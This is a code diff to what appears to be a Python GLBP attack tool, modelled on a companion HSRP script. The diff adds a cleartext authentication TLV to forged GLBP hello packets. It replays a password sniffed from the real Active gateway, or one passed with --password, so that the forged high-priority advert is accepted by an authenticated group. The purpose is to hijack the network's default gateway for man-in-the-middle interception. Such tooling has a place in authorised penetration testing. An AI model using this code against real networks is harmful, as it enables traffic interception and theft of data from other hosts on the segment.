@@ -49,6 +49,11 @@ TLV_HELLO = 1
 TLV_REQRESP = 2
 TLV_AUTH = 3
 
+# Cleartext ("plaintext") auth type inside a TLV_AUTH, and the fixed width of
+# the password field Cisco puts on the wire.
+GLBP_AUTH_PLAINTEXT = 1
+GLBP_AUTH_LEN = 8
+
 GLBP_MAX_PRIORITY = 255
 
 # Host state restored exactly once however the attack ends (mirrors hsrp.py).
@@ -215,8 +220,41 @@ def build_hello_tlv(glbp_packet, priority):
     )
 
 
+def build_auth_tlv(password):
+    """Build a cleartext-auth TLV carrying `password`.
+
+    GLBP cleartext auth is a fixed 8-byte field, so longer strings are
+    truncated and shorter ones null-padded. The TLV layout (type, whole-TLV
+    length, auth type, reserved, body) matches what tshark dissects and what
+    parse_glbp() reads back.
+    """
+    body = password.encode('utf-8', 'ignore')[:GLBP_AUTH_LEN]
+    body = body + b'\x00' * (GLBP_AUTH_LEN - len(body))
+    return (
+        struct.pack('B', TLV_AUTH) +            # type
+        struct.pack('B', 4 + len(body)) +       # length (whole TLV)
+        struct.pack('B', GLBP_AUTH_PLAINTEXT) + # auth type = cleartext
+        struct.pack('B', 0) +                   # reserved
+        body
+    )
+
+
+def glbp_auth_password(glbp_packet):
+    """The cleartext auth string to echo back in our advert, or None.
+
+    An explicit --password wins; otherwise fall back to the string we sniffed
+    from the real Active gateway. '<md5>' is never a usable cleartext string
+    (and MD5 groups are filtered out at scan time anyway), so it yields None.
+    """
+    password = user_var.password or glbp_packet.authentication
+    if not password or password == '<md5>':
+        return None
+    return password
+
+
 def build_payload(glbp_packet, priority):
-    """Build a full GLBP PDU (header + hello TLV)."""
+    """Build a full GLBP PDU (header + hello TLV, plus a cleartext-auth TLV
+    when the group authenticates and we have a password to present)."""
     header = (
         struct.pack('B', 1) +                       # version
         struct.pack('B', 0) +                       # unknown
@@ -224,7 +262,12 @@ def build_payload(glbp_packet, priority):
         struct.pack('>H', 0) +                      # unknown
         _owner_id_bytes(user_var.interface)         # owner id (our MAC)
     )
-    return header + build_hello_tlv(glbp_packet, priority)
+    pdu = header + build_hello_tlv(glbp_packet, priority)
+
+    password = glbp_auth_password(glbp_packet)
+    if password:
+        pdu += build_auth_tlv(password)
+    return pdu
 
 
 def payload_glbp_packet(glbp_packet):
